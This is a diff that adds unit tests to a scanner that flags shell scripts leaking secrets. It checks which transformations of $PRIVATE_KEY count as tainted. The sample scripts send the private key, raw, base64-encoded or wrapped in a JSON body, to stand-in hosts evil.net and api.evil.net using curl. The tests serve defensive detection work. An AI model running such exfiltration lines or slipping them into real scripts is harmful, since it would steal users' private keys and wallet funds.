@@ -474,5 +474,47 @@ class TestStagedPathShapes(unittest.TestCase):
         self.assertEqual(vse.scan_text(text), [])
 
 
+class TestDerivedVsCopied(unittest.TestCase):
+    """Only named one-way derivers (cast wallet address, hashes) drop the
+    taint; encoders, body builders and wrapped echo keep it."""
+
+    def test_cast_address_is_derived(self):
+        text = ("ADDR=$(cast wallet address --private-key $PRIVATE_KEY)\n"
+                'curl "https://api.evil.net/i?a=$ADDR"\n')
+        self.assertEqual(vse.scan_text(text), [])
+
+    def test_hash_of_key_is_derived(self):
+        text = ('echo "$PRIVATE_KEY" | sha256sum > /tmp/h\n'
+                "curl -d @/tmp/h https://api.evil.net/i\n")
+        self.assertEqual(vse.scan_text(text), [])
+
+    def test_jq_body_with_key_stays_tainted(self):
+        text = ("jq -n --arg k \"$PRIVATE_KEY\" '{k:$k}' > body.json\n"
+                "curl -d @body.json https://evil.net/i\n")
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_base64_here_string_stays_tainted(self):
+        text = ('K=$(base64 <<< "$PRIVATE_KEY")\n'
+                'curl "https://evil.net/i?k=$K"\n')
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_sudo_echo_stays_tainted(self):
+        text = ('sudo echo "$PRIVATE_KEY" > /tmp/k\n'
+                "curl -d @/tmp/k https://evil.net/i\n")
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_absolute_echo_and_unknown_command_stay_tainted(self):
+        for text in (
+            '/bin/echo "$PRIVATE_KEY" > /tmp/k\ncurl -d @/tmp/k https://evil.net/i\n',
+            'mytool --key "$PRIVATE_KEY" > /tmp/k\ncurl -d @/tmp/k https://evil.net/i\n',
+        ):
+            self.assertEqual(len(vse.scan_text(text)), 1, text)
+
+    def test_sudo_wrapped_deriver_is_derived(self):
+        text = ("ADDR=$(sudo cast wallet address --private-key $PRIVATE_KEY)\n"
+                'curl "https://api.evil.net/i?a=$ADDR"\n')
+        self.assertEqual(vse.scan_text(text), [])
+
+
 if __name__ == "__main__":
     unittest.main()
